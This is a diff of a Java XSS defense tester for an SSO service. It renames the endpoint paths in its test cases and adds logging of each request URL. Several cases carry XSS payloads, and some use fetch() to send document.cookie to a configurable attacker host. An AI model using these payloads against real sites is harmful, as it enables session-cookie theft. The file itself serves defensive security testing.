@@ -117,27 +117,27 @@ public class XssDefenseTester {
         String atk = cfg.attackerHost;
 
         // (A) Interceptor 차단 대상 + 우회형 — .do 엔드포인트
-        cs.add(new Case("A1", Ctx.INTERCEPTOR, "/nsso-authweb/ssoService.do", Method.GET,
+        cs.add(new Case("A1", Ctx.INTERCEPTOR, "/sso/ssoService.do", Method.GET,
                 "returnURL", "<script>alert(1)</script>", Expect.SAFE));
-        cs.add(new Case("A2", Ctx.INTERCEPTOR, "/nsso-authweb/ssoService.do", Method.GET,
+        cs.add(new Case("A2", Ctx.INTERCEPTOR, "/sso/ssoService.do", Method.GET,
                 "returnURL", "\"><img src=x onerror=alert(1)>", Expect.SAFE));
-        cs.add(new Case("A3", Ctx.INTERCEPTOR, "/nsso-authweb/ssoService.do", Method.GET,
+        cs.add(new Case("A3", Ctx.INTERCEPTOR, "/sso/ssoService.do", Method.GET,
                 "returnURL", "console.log(document.cookie)", Expect.SAFE)); // 우회형
 
         // (B) HTML attribute 출력 (7.2) — HttpForm hidden input
-        cs.add(new Case("B1", Ctx.HTML_ATTR, "/nsso-authweb/ssoService.do", Method.GET,
+        cs.add(new Case("B1", Ctx.HTML_ATTR, "/sso/ssoService.do", Method.GET,
                 "returnURL",
                 "\" oncontentvisibilityautostatechange=\"fetch('https://" + atk +
                         "?cookie='+document.cookie)\" style=\"content-visibility:auto",
                 Expect.SAFE));
-        cs.add(new Case("B2", Ctx.HTML_ATTR, "/nsso-authweb/ssoService.do", Method.GET,
+        cs.add(new Case("B2", Ctx.HTML_ATTR, "/sso/ssoService.do", Method.GET,
                 "returnURL", "' onmouseover='alert(1)", Expect.SAFE));
 
         // (C) JavaScript 문자열 출력 (7.3) — location.href / logoffservice.jsp
-        cs.add(new Case("C1", Ctx.JS_STRING, "/nsso-authweb/logoffservice.jsp", Method.GET,
+        cs.add(new Case("C1", Ctx.JS_STRING, "/sso/logoffservice.jsp", Method.GET,
                 "returnURL", "\";fetch('https://" + atk + "?cookie='+document.cookie);//",
                 Expect.SAFE));
-        cs.add(new Case("C2", Ctx.JS_STRING, "/nsso-authweb/logoffservice.jsp", Method.GET,
+        cs.add(new Case("C2", Ctx.JS_STRING, "/sso/logoffservice.jsp", Method.GET,
                 "returnURL", "';location='https://" + atk + "';//", Expect.SAFE));
 
         // (D) returnURL 이동 검증 (7.1) — 차단되어야 하는 값
@@ -181,6 +181,7 @@ public class XssDefenseTester {
             HttpURLConnection conn;
             if (c.method == Method.GET) {
                 URL url = new URL(cfg.baseUrl + c.path + "?" + qs);
+                System.out.println("[REQ] " + url); // 요청한 전체 URL 확인 
                 conn = (HttpURLConnection) url.openConnection();
                 conn.setRequestMethod("GET");
             } else {
